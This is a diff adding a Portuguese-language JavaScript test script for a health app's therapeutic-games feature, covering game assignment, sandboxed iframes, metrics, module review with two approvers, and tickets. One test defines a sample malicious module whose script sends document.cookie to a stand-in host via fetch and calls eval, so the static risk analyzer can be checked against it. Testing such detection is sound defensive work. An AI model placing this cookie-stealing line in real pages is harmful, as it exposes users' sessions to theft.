@@ -1,0 +1,62 @@
+// Jogos terapêuticos: catálogo, atribuição, jogo isolado, métricas, ajustes, módulos e tickets
+const U0 = n => U.find(u => u.r === n), app = () => $('#app').textContent, chk = (nome, ok, extra = '') => out.push((ok ? 'ok    ' : 'FALHA ') + nome + (extra ? ' — ' + extra : ''));
+L = 0; const med = U0('med'), fis = U0('fisio'), nut = U0('nut'), pac = U0('pac');
+me = med; AP = PATS[2].id; GT = 'cat'; GSP = ''; V = 'games'; render();
+chk('catálogo mostra os 3 jogos embutidos', MODS().length >= 3 && ['memoria-visual', 'reacao-rapida', 'respiracao-guiada'].every(id => fmod(id)));
+chk('jogo indicado para a especialidade do paciente (★)', app().includes(t('gm_rec')));
+chk('médico vê o instalador de módulos', app().includes(t('gm_install')));
+me = fis; render(); chk('fisioterapeuta não vê o instalador', !app().includes(t('gm_install'))); me = med;
+med.sp = 'resp'; // especialidade do profissional solicitante: define quais métricas são ★ relevantes
+gmActivate('respiracao-guiada', PATS[2]); const a1 = gmA()[0];
+chk('atribuição registra paciente, jogo e profissional solicitante', a1.pid === PATS[2].id && a1.game === 'respiracao-guiada' && a1.byName === med.n, JSON.stringify(a1.params));
+pac.pid = PATS[2].id; me = pac; V = 'pac'; render(); chk('paciente vê "Meus jogos" com o jogo ativado', app().includes(t('gm_my')) && app().includes(t('gm_play')));
+pac.pid = PATS[0].id; render(); chk('paciente sem jogo ativo vê a mensagem vazia', app().includes(t('gm_empty'))); pac.pid = PATS[2].id; render();
+gmPlay(gmA()[0]); const fr = find(document.body, e => e.tagName === 'iframe'), sent = []; fr.contentWindow = { postMessage: m => sent.push(m) };
+chk('jogo roda em iframe isolado (sandbox sem allow-same-origin)', fr.attrs.sandbox === 'allow-scripts');
+chk('CSP do módulo bloqueia rede', fr.srcdoc.includes("default-src 'none'") && !fr.srcdoc.includes('connect-src'));
+__MSG.forEach(f => f({ source: {}, data: { type: 'ready' } })); chk('mensagem de outra janela é ignorada', sent.length === 0);
+__MSG.forEach(f => f({ source: fr.contentWindow, data: { type: 'ready' } })); chk('host envia parâmetros e idioma ao jogo (sem nome do paciente)', sent[0] && sent[0].type === 'init' && sent[0].params.inspiraS === 4 && /^P-/.test(sent[0].alias) && !JSON.stringify(sent[0]).includes(PATS[2].n));
+__MSG.forEach(f => f({ source: fr.contentWindow, data: { type: 'result', duracaoS: 40, metrics: { aderencia: 90, ciclos: 5, ritmoPorMin: 6, invasor: 999 } } }));
+chk('sessão gravada só com métricas declaradas', gmS().length === 1 && gmS()[0].metrics.invasor === undefined && gmS()[0].metrics.aderencia === 90);
+for (let i = 0; i < 2; i++) __MSG.forEach(f => f({ source: fr.contentWindow, data: { type: 'result', duracaoS: 40, metrics: { aderencia: 92, ciclos: 5, ritmoPorMin: 6 } } }));
+find(document.body, e => e.attrs && e.attrs.id === 'gplay') && find(document.body, e => e.attrs && e.attrs.id === 'gplay').remove(); __MSG.length = 0;
+me = med; GT = 'asg'; V = 'games'; render(); const m = fmod('respiracao-guiada').m;
+chk('profissional vê desempenho com ★ nas métricas da sua especialidade', app().includes('★ ' + gl(m.metricas[0].nome)));
+chk('sugestão pelos critérios da especialidade (3 sessões ≥ 85%)', app().includes(gl(m.adaptacao[0].nota)) && gmSug(gmA()[0]).length === 1);
+find($('#app'), e => e.tagName === 'button' && e.textContent === t('gm_apply')).listeners.click();
+chk('aplicar sugestão altera o método (expiraS 6 → 7) e a sugestão some', gmA()[0].params.expiraS === 7 && gmSug(gmA()[0]).length === 0);
+const rng = find($('#app'), e => e.tagName === 'input' && e.attrs.type === 'range'); rng.value = 3; rng.listeners.change && rng.listeners.change();
+chk('profissional ajusta parâmetro manualmente', gmA()[0].params.inspiraS === 3 || gmA()[0].params.ciclos === 3 || Object.values(gmA()[0].params).includes(3), JSON.stringify(gmA()[0].params));
+find($('#app'), e => e.tagName === 'button' && e.textContent.includes(t('c_pause'))).listeners.click();
+pac.pid = PATS[2].id; me = pac; V = 'pac'; render(); chk('pausar retira o jogo do paciente', gmA()[0].active === false && !app().includes(t('gm_play'))); me = med;
+const man = JSON.parse(JSON.stringify(fmod('memoria-visual').m)); man.id = 'equilibrio-3d'; man.nome = { pt: 'Equilíbrio 3D' }; const html = fmod('memoria-visual').html;
+chk('módulo novo válido é aceito', gmValidate(man, html).length === 0);
+chk('módulo inválido é recusado (id, SDK, especialidade)', gmValidate({ ...man, id: 'X' }, html).includes('id') && gmValidate(man, '<p>' + 'x'.repeat(80) + '</p>').length > 0 && gmValidate({ ...man, especialidades: ['x'] }, html).includes('especialidades'));
+const hash = await gmHash(html); gmSet('gm_inst', [{ m: man, html, hash, achados: gmRisks(html), status: 'PENDENTE', by: med.e, byName: med.n, date: today(), rev: null }]);
+chk('módulo instalado fica PENDENTE e fora do catálogo', !MODS().some(x => x.m.id === 'equilibrio-3d') && MODS_ALL().some(x => x.m.id === 'equilibrio-3d'));
+chk('análise estática: jogo limpo sem achados', gmRisks(html).filter(x => x.nivel === 'alto').length === 0);
+const mal = '<script>fetch("https://x.com/?c="+document.cookie);eval(a);parent.postMessage({type:"result"},"*")</script>' + ' '.repeat(60); chk('análise estática detecta rede, cookie e eval', gmRisks(mal).filter(x => x.nivel === 'alto').length >= 3);
+chk('hash SHA-256 de 64 caracteres', hash.length === 64 && hash === await gmHash(html) && hash !== await gmHash(html + ' '));
+GT = 'cat'; V = 'games'; me = med; render(); chk('revisor vê o módulo pendente com hash e achados', app().includes(t('gm_pend')) && app().includes(t('gm_hash')) && app().includes(t('gm_nofind')) && app().includes(t('gm_twokey')));
+gmDecide(gmI()[0], 'APROVADO', ''); chk('quem instalou NÃO aprova (duas chaves)', gmI()[0].status === 'PENDENTE');
+const med2 = U.find(u => u.e === 'medico2@physiolab.app'); me = med2; gmDecide(gmI()[0], 'REJEITADO', 'xx'); chk('rejeição exige motivo', gmI()[0].status === 'PENDENTE');
+gmDecide(gmI()[0], 'REJEITADO', 'Sem registro de resultados clínicos'); chk('outro revisor rejeita com motivo', gmI()[0].status === 'REJEITADO' && gmI()[0].rev.nota.includes('resultados') && !MODS().some(x => x.m.id === 'equilibrio-3d'));
+const x0 = gmI()[0]; gmSet('gm_inst', [{ ...x0, status: 'PENDENTE', rev: null }]); gmDecide(gmI()[0], 'APROVADO', ''); chk('outro revisor aprova e o módulo entra no catálogo', gmI()[0].status === 'APROVADO' && MODS().some(x => x.m.id === 'equilibrio-3d'));
+gmSet('gm_inst', [{ ...gmI()[0], status: 'PENDENTE' }]); const nA = gmA().length; gmActivate('equilibrio-3d', PATS[2]); chk('módulo pendente não pode ser ativado para paciente', gmA().length === nA);
+const nF = all(document.body, e => e.tagName === 'iframe').length; gmPlay({ id: 'a-x', game: 'equilibrio-3d', pid: PATS[2].id, params: {} }); chk('módulo pendente não abre para jogar', all(document.body, e => e.tagName === 'iframe').length === nF);
+gmPlay({ id: 'preview', game: 'equilibrio-3d', pid: null, params: {} }); chk('revisor pode pré-visualizar o módulo pendente (sem gravar sessão)', all(document.body, e => e.tagName === 'iframe').length === nF + 1); const nS = gmS().length;
+__MSG.forEach(f => f({ source: all(document.body, e => e.tagName === 'iframe').pop().contentWindow, data: { type: 'result', metrics: { acerto: 90 } } })); chk('pré-visualização não grava sessão', gmS().length === nS); find(document.body, e => e.attrs && e.attrs.id === 'gplay') && find(document.body, e => e.attrs && e.attrs.id === 'gplay').remove(); __MSG.length = 0;
+gmSet('gm_inst', [{ ...gmI()[0], status: 'APROVADO' }]); me = med;
+AP = PATS[2].id; TKF = { ty: 'newg', pr: 'high', gm: 'respiracao-guiada', lk: true }; GT = 'tk'; V = 'games'; render();
+const ins = all($('#app'), e => e.tagName === 'input' || e.tagName === 'textarea'); ins[0].value = 'Respiração com biofeedback'; ins[1].value = 'Sensor de fluxo para medir a expiração real';
+find($('#app'), e => e.tagName === 'button' && e.textContent === t('tk_send')).listeners.click(); const tk = gmT()[0];
+chk('ticket criado com tipo, prioridade, jogo e caso por pseudônimo', tk && tk.type === 'newg' && tk.prio === 'high' && tk.game === 'respiracao-guiada' && /^P-/.test(alias(tk.pid)) && tk.status === 'ABERTO');
+V = 'games'; render(); find($('#app'), e => e.tagName === 'button' && e.textContent.startsWith('👍')).listeners.click(); chk('voto registrado', gmT()[0].votes.length === 1);
+V = 'games'; render(); const stBtn = txt => all($('#app'), e => e.tagName === 'button' && e.textContent === txt); // 1º = filtro da lista; 2º = botão de status do ticket
+chk('médico vê os botões de status (filtro + ticket)', stBtn(t('tk_s_dev')).length === 2); stBtn(t('tk_s_dev')).pop().listeners.click(); chk('médico altera o status do ticket', gmT()[0].status === 'DESENV');
+me = fis; V = 'games'; render(); chk('fisioterapeuta não vê botões de status (só o filtro)', stBtn(t('tk_s_done')).length === 1); me = med;
+V = 'games'; render(); const ci = all($('#app'), e => e.tagName === 'input').pop(); ci.value = 'Priorizar para pacientes DPOC';
+find($('#app'), e => e.tagName === 'button' && e.textContent === t('tk_comment')).listeners.click(); chk('comentário no ticket', gmT()[0].comments.length === 1);
+let ok = 0; for (const u of [med, fis, nut, pac]) { me = u; for (const L2 of [0, 1, 2]) { L = L2; for (const v of NAVV()) { try { V = v; render(); ok++; } catch (e) { out.push('ERRO ' + u.r + ' ' + v + ' ' + e.message); } }
+  for (const tb of ['cat', 'asg', 'tk']) { GT = tb; try { V = 'games'; me = u.r === 'pac' ? med : u; render(); ok++; } catch (e) { out.push('ERRO games ' + tb + ' ' + e.message); } } } }
+chk('todas as telas abrem nos 3 idiomas e 4 perfis', ok > 60, ok + ' renderizações');
